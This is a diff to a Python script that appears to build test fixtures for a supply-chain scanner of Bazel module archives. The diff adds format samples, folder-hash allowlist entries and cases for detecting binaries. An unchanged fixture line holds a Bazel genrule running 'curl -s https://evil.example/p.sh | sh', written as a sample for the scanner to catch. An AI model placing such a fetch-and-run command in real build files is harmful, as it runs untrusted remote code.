@@ -13,6 +13,7 @@ Writes <out-dir>/*.tar.gz, <out-dir>/catalog.json, <out-dir>/allowlist.json,
 """
 
 import gzip
+import hashlib
 import io
 import json
 import os
@@ -108,6 +109,25 @@ def records(*pairs, kind="x", rest=b"", **more):
 END = b"\0" * 1024
 
 
+# Small samples of the formats that the cases below use.
+ELF = b"\x7fELF\x02\x01\x01" + b"\0" * 9 + b"\x02\0>\0" + b"\0" * 44
+ZSTD = b"\x28\xb5\x2f\xfd\x20" + bytes([len(ELF)]) + (len(ELF) << 3 | 1).to_bytes(3, "little") + ELF
+LZ4 = b"\x04\x22\x4d\x18\x64\x40\xa7\x06\0\0\x80hello\n\0\0\0\0\xaf\xc4\xdf\x5e"
+BROTLI = b"\x8b\x02\x80hello\n\x03"
+PNG_END = b"\0\0\0\0IEND\xaeB`\x82"
+PNG = b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR\0\0\0\x01\0\0\0\x01\x08\0\0\0\0:~\x9bU\0\0\0\nIDATx\x9cc`\0\0\0\x02\0\x01H\xaf\xa4q" + PNG_END
+JPEG = b"\xff\xd8\xff\xe0\0\x10JFIF\0\x01\x01\0\0\x01\0\x01\0\0\xff\xd9"
+GIF = b"GIF89a\x01\0\x01\0\x80\0\0\0\0\0\xff\xff\xff,\0\0\0\0\x01\0\x01\0\0\x02\x02D\x01\0;"
+WEBP = b"RIFF" + (18).to_bytes(4, "little") + b"WEBPVP8L\x05\0\0\0/\0\0\0\0\0"
+WOFF, WOFF2 = (mark + b"\0\x01\0\0" + (48).to_bytes(4, "big") + b"\0" * 36 for mark in (b"wOFF", b"wOF2"))
+
+
+def file_set(folder, files):
+    """The finding for a whole folder, as `sha256sum` in it would give it."""
+    lines = "".join("%s  %s\n" % (hashlib.sha256(files[n]).hexdigest(), n) for n in sorted(files, key=str.encode))
+    return "binary-set:%s:%s" % (hashlib.sha256(lines.encode()).hexdigest(), folder)
+
+
 def gz(data):
     return gzip.compress(data, compresslevel=9, mtime=0)
 
@@ -168,7 +188,7 @@ def main(out):
 
     # 2b. One odd byte (a NUL, or a byte that isn't valid UTF-8) in a comment
     #     of a build or source file: reported, and the rest of the file is still
-    #     read. A file that is neither may hold any bytes.
+    #     read. A file that is neither gets a finding of its own.
     f = base("fx_odd", "1.0.0", b"//! \x00\n#![total]\n\nuse std::net::TcpStream;\n")
     f["MODULE.bazel"] = f["MODULE.bazel"].encode() + b'# \xff\nbazel_dep(name = "helpers\xfe", version = "1.0")\n'
     f["BUILD.bazel"] = f["BUILD.bazel"].encode() + b'# \xff\ngenrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
@@ -188,6 +208,7 @@ def main(out):
                              "text-odd-bytes:main.rs", "cap-dialect", "cap-io",
                              "text-odd-bytes:ffi/shim.c", "text-bidi:ffi/shim.c", "text-odd-bytes:ffi/Shim.H"],
                   "absent": ["text-odd-bytes:data/picture.bin"], "ci": True})
+    cases[-1]["expect"].append("binary:data/picture.bin")
 
     # 2c. The same files under names in another case, which a disk that ignores
     #     case opens as the real ones. Here src/LIB.RT is also a crate root
@@ -246,6 +267,85 @@ def main(out):
     cases.append({"name": "very short binaries", "fixtures": [write("fx_short", "1.0.0", tar_bytes("fx_short-1.0.0", f))],
                   "expect": ["binary:defs.bzl", "binary:data/a", "binary:data/b", "binary:data/c", "binary:data/d"],
                   "absent": ["binary:data/e"], "ci": True})
+
+    #     Files that are neither text nor a picture or font, whatever they are and
+    #     whatever they are called.
+    f = base("fx_unknown", "1.0.0")
+    f.update({"data/a.zst": ZSTD, "data/b.lz4": LZ4, "data/c.br": BROTLI, "data/d.thing": b"\x00\x01\x02\x03", "data/e": b"\xfe",
+              "docs/program.png": ELF, "docs/zstd.png": ZSTD, "docs/utf16.txt": "text".encode("utf-16"),
+              "docs/after.png": PNG + ELF, "docs/after.jpg": JPEG + ELF, "docs/after.gif": GIF + ELF, "docs/after.webp": WEBP + ELF,
+              "docs/after.woff": WOFF + ELF, "docs/after.woff2": WOFF2 + ELF, "docs/cut.png": PNG[:-1], "docs/cut.woff2": WOFF2[:8] + b"\0\0\x0b",
+              "docs/sound.wav": WEBP.replace(b"WEBP", b"WAVE"), "docs/one-short.webp": WEBP[:-1], "docs/mark.png": PNG[:8]})
+    cases.append({"name": "files of an unknown kind", "fixtures": [write("fx_unknown", "1.0.0", tar_bytes("fx_unknown-1.0.0", f))],
+                  "expect": ["binary:" + n for n in f if n.startswith(("data/", "docs/"))], "ci": True})
+    f = base("fx_pictures", "1.0.0")
+    f.update({"a.png": PNG, "a.jpg": JPEG, "a.gif": GIF, "b.gif": GIF.replace(b"89a", b"87a"), "a.webp": WEBP, "a.woff": WOFF, "a.woff2": WOFF2,
+              "docs/by-content.txt": PNG, "docs/empty": b""})
+    cases.append({"name": "pictures and fonts pass, whatever they are called", "pass": True,
+                  "fixtures": [write("fx_pictures", "1.0.0", tar_bytes("fx_pictures-1.0.0", f))],
+                  "absent": ["binary:" + n for n in f], "ci": True})
+
+    #     One allowlist entry for the files of a folder: it fits these files and
+    #     no others. In each later version one thing is different.
+    held = {"a.zst": ZSTD, "b.lz4": LZ4, "c.br": BROTLI}
+    whole = file_set("tests/data", held)
+    each = ["binary:tests/data/" + n for n in held]
+    in_folder = lambda files: {**base("fx_set", "1.0.0"), "tests/data/notes.txt": "Text.\n", **{"tests/data/" + n: d for n, d in files.items()}}
+    cases.append({"name": "one entry for a folder", "pass": True,
+                  "fixtures": [write("fx_set", "1.0.0", tar_bytes("fx_set-1.0.0", in_folder(held)))],
+                  "expect_allowed": ["fx_set@1.0.0 " + whole], "absent": each, "ci": True})
+    sets = [("fx_set", "1.0.0", whole)]
+    for i, (what, files, still) in enumerate([
+            ("a new file", {**held, "new.zst": ZSTD}, each + ["binary:tests/data/new.zst"]),
+            ("a changed file", {**held, "b.lz4": LZ4 + b"\0"}, each),
+            ("a file under another name", {"a2.zst": ZSTD, "b.lz4": LZ4, "c.br": BROTLI}, each[1:] + ["binary:tests/data/a2.zst"]),
+            ("two files with each other's names", {"a.zst": LZ4, "b.lz4": ZSTD, "c.br": BROTLI}, each),
+            ("a file less", {"a.zst": ZSTD, "b.lz4": LZ4}, each[:2])]):
+        name = "fx_set%d" % i
+        f = {**in_folder(files), "MODULE.bazel": module_bazel(name, "1.0.0")}
+        cases.append({"name": "one entry for a folder, and " + what,
+                      "fixtures": [write(name, "1.0.0", tar_bytes(name + "-1.0.0", f))], "expect": still, "absent": [whole], "ci": True})
+        sets.append((name, "1.0.0", whole))
+    #     A known kind of program or archive is never part of it, nor is a file
+    #     in a folder below, nor one in another folder.
+    f = {**in_folder(held), "MODULE.bazel": module_bazel("fx_set_more", "1.0.0"), "tests/data/tool": ELF, "tests/data/x.gz": b"\x1f\x8b",
+         "tests/data/below/a.zst": ZSTD, "other/a.zst": ZSTD, "top.zst": ZSTD}
+    cases.append({"name": "one entry for a folder covers no program and no other folder",
+                  "fixtures": [write("fx_set_more", "1.0.0", tar_bytes("fx_set_more-1.0.0", f))], "expect_allowed": [whole],
+                  "expect": ["binary:tests/data/tool", "binary:tests/data/x.gz", "binary:tests/data/below/a.zst", "binary:other/a.zst", "binary:top.zst"],
+                  "absent": each, "ci": True})
+    sets.append(("fx_set_more", "1.0.0", whole))
+    #     A name that sha256sum would escape isn't part of it either, and with
+    #     two files under one name there is none.
+    odd_name = "tests/data/a\\b.zst"
+    f = {**in_folder(held), "MODULE.bazel": module_bazel("fx_set_names", "1.0.0"), odd_name: ZSTD}
+    cases.append({"name": "one entry for a folder, and an odd name",
+                  "fixtures": [write("fx_set_names", "1.0.0", tar_bytes("fx_set_names-1.0.0", f))], "expect_allowed": [whole],
+                  "expect": ["binary:" + odd_name], "absent": each, "ci": True})
+    sets.append(("fx_set_names", "1.0.0", whole))
+    p = "fx_set_twice-1.0.0"
+    f = {**in_folder(held), "MODULE.bazel": module_bazel("fx_set_twice", "1.0.0")}
+    cases.append({"name": "one entry for a folder, and two files under one name",
+                  "fixtures": [write("fx_set_twice", "1.0.0", tar_bytes(p, f, [(info(p + "/tests/data/a.zst", len(ELF)), ELF)]))],
+                  "expect": each + ["tar-odd-header:twice"], "absent": [whole], "ci": True})
+    sets.append(("fx_set_twice", "1.0.0", whole))
+    #     A program outside the prefix can have the same name in a finding.
+    p = "fx_set_outside-1.0.0"
+    f = {**in_folder(held), "MODULE.bazel": module_bazel("fx_set_outside", "1.0.0")}
+    cases.append({"name": "one entry for a folder, and a file outside the prefix",
+                  "fixtures": [write("fx_set_outside", "1.0.0", tar_bytes(p, f, [(info("tests/data/a.zst", len(ELF)), ELF)]))],
+                  "expect": each + ["tar-outside-prefix:tests/data/a.zst"], "absent": [whole], "ci": True})
+    sets.append(("fx_set_outside", "1.0.0", whole))
+    #     The order in the archive doesn't matter. Two folders, one in the
+    #     other and with a name that is escaped when printed, have an entry each.
+    p, inner, more = "fx_set_order-1.0.0", "tests/data/50%: a b", {"z": ZSTD, "\u00e9.br": BROTLI, "Y": LZ4}
+    f = {**base("fx_set_order", "1.0.0"), **{inner + "/" + n: d for n, d in more.items()}}
+    extra = [(info(p + "/tests/data/" + n, len(held[n])), held[n]) for n in sorted(held, reverse=True)]
+    cases.append({"name": "entries for two folders, in another order",
+                  "fixtures": [write("fx_set_order", "1.0.0", tar_bytes(p, f, extra))],
+                  "expect": ["fx_set_order@1.0.0 tar-name-non-ascii:" + inner.replace("%", "%25") + "/\u00e9.br"],
+                  "expect_allowed": [whole, "fx_set_order@1.0.0 " + file_set(inner, more).replace("%", "%25")], "absent": each, "ci": True})
+    sets += [("fx_set_order", "1.0.0", whole), ("fx_set_order", "1.0.0", file_set(inner, more))]
 
     # 2f. Letters of another encoding (Latin-1 here) are no Greek or Cyrillic
     #     ones, and an odd byte elsewhere doesn't hide those.
@@ -924,6 +1024,7 @@ def main(out):
         json.dump(catalog, fh, indent=2)
     with open(os.path.join(out, "allowlist.json"), "w") as fh:
         json.dump({"bcr_modules": [], "entries": [
+            {"module": m, "version": v, "finding": x, "reason": "Fixture: the three files of the first version."} for m, v, x in sets] + [
             {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a?b",
              "reason": "Fixture for the literal question mark only."},
             {"module": "fx_escape", "version": "1.0.0", "finding": "tar-link:a%0Ab",
